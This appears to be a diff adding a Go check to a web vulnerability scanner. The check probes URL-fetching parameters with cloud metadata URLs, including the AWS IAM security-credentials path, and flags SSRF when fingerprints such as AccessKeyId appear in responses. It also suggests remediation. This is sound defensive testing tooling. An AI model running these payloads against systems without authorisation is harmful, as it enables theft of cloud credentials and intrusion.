@@ -1,0 +1,163 @@
+// tachyon/internal/checks/ssrf_metadata.go
+//
+// SS-001 — Cloud Metadata SSRF.
+//
+// Probes URL-fetcher parameters with cloud instance-metadata URLs
+// and looks for provider-specific fingerprints in the response body.
+// A hit confirms the server-side fetcher will resolve arbitrary URLs,
+// and — critically — that the cloud metadata service is reachable
+// from the app's network context.
+//
+// Providers covered:
+//
+//   AWS IMDSv1     http://169.254.169.254/latest/meta-data/
+//   GCP            http://metadata.google.internal/computeMetadata/v1/
+//                  (also 169.254.169.254/computeMetadata/v1/)
+//   Azure          http://169.254.169.254/metadata/instance
+//                  (requires header, we still try for fingerprint echo)
+//   DigitalOcean   http://169.254.169.254/metadata/v1/
+//   Alibaba        http://100.100.100.200/latest/meta-data/
+//
+// Parameter targeting: we bias toward names that clearly indicate a
+// URL-fetching context (url, fetch, proxy, redirect, image, avatar,
+// callback, webhook, ...), then fall back to other attack params.
+// This mirrors how OpenRedirect prioritises its param list.
+
+package checks
+
+import (
+	"context"
+	"fmt"
+	"net/http"
+	"net/url"
+	"strings"
+
+	"github.com/Zer0Daemon/tachyon/internal/engine"
+	"github.com/Zer0Daemon/tachyon/internal/httpx"
+	"github.com/Zer0Daemon/tachyon/types"
+)
+
+type SSRFMetadata struct{}
+
+func NewSSRFMetadata() *SSRFMetadata { return &SSRFMetadata{} }
+
+func (s *SSRFMetadata) ID() string          { return "SS-001" }
+func (s *SSRFMetadata) Name() string        { return "Cloud Metadata SSRF" }
+func (s *SSRFMetadata) Description() string { return "Probes URL-fetcher params for cloud metadata access" }
+
+type metadataProbe struct {
+	provider    string
+	url         string
+	fingerprint []string // any match in body confirms
+}
+
+// Each probe's fingerprints are drawn from real metadata responses —
+// generic enough to survive API version drift but specific enough to
+// avoid false positives on the target's own error pages.
+var metadataProbes = []metadataProbe{
+	{"aws", "http://169.254.169.254/latest/meta-data/",
+		[]string{"ami-id", "instance-id", "instance-type", "iam/", "hostname\n"}},
+	{"aws-iam", "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+		[]string{"AccessKeyId", "SecretAccessKey", "Token"}},
+	{"gcp", "http://metadata.google.internal/computeMetadata/v1/",
+		[]string{"computeMetadata", "project-id", "instance/"}},
+	{"gcp-numeric", "http://169.254.169.254/computeMetadata/v1/",
+		[]string{"computeMetadata", "project-id", "instance/"}},
+	{"azure", "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+		[]string{"compute", "azEnvironment", "vmId", "subscriptionId"}},
+	{"digitalocean", "http://169.254.169.254/metadata/v1/",
+		[]string{"droplet_id", "region", "interfaces/"}},
+	{"alibaba", "http://100.100.100.200/latest/meta-data/",
+		[]string{"instance-id", "region-id", "zone-id"}},
+}
+
+func paramSuggestsFetcher(name string) bool {
+	lower := strings.ToLower(name)
+	for _, hint := range []string{
+		"url", "uri", "path", "src", "source", "dest", "target", "host",
+		"fetch", "proxy", "redirect", "forward", "callback", "webhook",
+		"image", "img", "avatar", "photo", "picture", "thumbnail",
+		"feed", "rss", "xml", "file", "link", "load", "import",
+	} {
+		if lower == hint || strings.Contains(lower, hint) {
+			return true
+		}
+	}
+	return false
+}
+
+func (s *SSRFMetadata) Run(ctx context.Context, client *httpx.Client, ep engine.Endpoint) ([]types.Finding, []engine.Endpoint, error) {
+	base, err := url.Parse(ep.URL)
+	if err != nil {
+		return nil, nil, nil
+	}
+
+	all := attackParams(base)
+	// Prioritise URL-fetcher-looking params.
+	params := make([]string, 0, len(all))
+	var trailing []string
+	for _, p := range all {
+		if paramSuggestsFetcher(p) {
+			params = append(params, p)
+		} else {
+			trailing = append(trailing, p)
+		}
+	}
+	params = append(params, trailing...)
+
+	var findings []types.Finding
+	for _, param := range params {
+		for _, probe := range metadataProbes {
+			if ctx.Err() != nil {
+				return findings, nil, nil
+			}
+
+			u := *base
+			q := u.Query()
+			q.Set(param, probe.url)
+			q.Set("_tachyon", randomHex(6))
+			u.RawQuery = q.Encode()
+
+			rsp, err := client.Get(ctx, u.String())
+			if err != nil || rsp == nil {
+				continue
+			}
+			// Look for any provider fingerprint in the response body.
+			body := string(rsp.Body)
+			hit := ""
+			for _, fp := range probe.fingerprint {
+				if strings.Contains(body, fp) {
+					hit = fp
+					break
+				}
+			}
+			if hit == "" {
+				continue
+			}
+
+			findings = append(findings, types.Finding{
+				VulnerabilityID: "SS-001",
+				Severity:        "CRITICAL",
+				Description:     fmt.Sprintf("SSRF to %s metadata service at %s (param=%s)", probe.provider, ep.URL, param),
+				Remediation:     "Validate URLs supplied to server-side fetchers against an allow-list of approved hosts. Block the cloud metadata IP ranges (169.254.169.254, 100.100.100.200, fd00:ec2::254) at the app layer. On AWS, migrate to IMDSv2 which requires a session token and is resistant to SSRF. Run fetchers in a network namespace that has no route to the metadata service.",
+				Request:         types.ScanRequest{URL: u.String(), Method: http.MethodGet, InjectedParam: param},
+				HTTPResponse:    rsp.Body,
+				Verification: types.Verification{
+					Status:     "verified",
+					Confidence: 0.97,
+					Method:     "fingerprint-in-response",
+				},
+				Evidence: []types.Evidence{{
+					Step:       "trigger",
+					Title:      "Metadata fingerprint observed",
+					URL:        u.String(),
+					StatusCode: rsp.StatusCode,
+					Snippet:    snippetPrefix(body, 200),
+					Notes:      fmt.Sprintf("provider=%s param=%s matched_fingerprint=%q", probe.provider, param, hit),
+				}},
+			})
+			return findings, nil, nil // stop on first hit for this endpoint
+		}
+	}
+	return findings, nil, nil
+}
